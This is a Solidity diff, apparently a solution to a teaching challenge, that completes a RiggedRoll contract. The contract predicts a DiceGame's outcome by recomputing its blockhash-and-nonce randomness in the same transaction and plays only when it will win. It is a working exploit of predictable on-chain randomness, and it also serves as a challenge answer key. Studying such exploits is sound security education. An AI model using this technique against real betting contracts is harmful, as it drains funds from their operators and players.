@@ -10,13 +10,17 @@ contract RiggedRoll is Ownable {
     /// Errors //////
     /////////////////
 
-    // Errors go here...
+    error NotEnoughETH(uint256 required, uint256 available);
+    error NotWinningRoll(uint256 roll);
+    error InsufficientBalance(uint256 requested, uint256 available);
+    error WithdrawFailed();
 
     //////////////////////
     /// State Variables //
     //////////////////////
 
     DiceGame public diceGame;
+    uint256 public constant ROLL_COST = 0.002 ether;
 
     ///////////////////
     /// Constructor ///
@@ -30,5 +34,29 @@ contract RiggedRoll is Ownable {
     /// Functions /////
     ///////////////////
 
-    // Functions go here...
+    /// @notice Work out the roll exactly as DiceGame will, and only play when it wins.
+    function riggedRoll() external {
+        uint256 available = address(this).balance;
+        if (available < ROLL_COST) revert NotEnoughETH(ROLL_COST, available);
+
+        // Same transaction, same block: blockhash and nonce are the values DiceGame is about to use
+        bytes32 prevHash = blockhash(block.number - 1);
+        bytes32 hash = keccak256(abi.encodePacked(prevHash, address(diceGame), diceGame.nonce()));
+        uint256 roll = uint256(hash) % 16;
+
+        if (roll > 5) revert NotWinningRoll(roll);
+
+        diceGame.rollTheDice{ value: ROLL_COST }();
+    }
+
+    /// @notice Prizes are paid to this contract, so the owner needs a way to take them out.
+    function withdraw(address _addr, uint256 _amount) external onlyOwner {
+        uint256 available = address(this).balance;
+        if (_amount > available) revert InsufficientBalance(_amount, available);
+
+        (bool success, ) = payable(_addr).call{ value: _amount }("");
+        if (!success) revert WithdrawFailed();
+    }
+
+    receive() external payable {}
 }
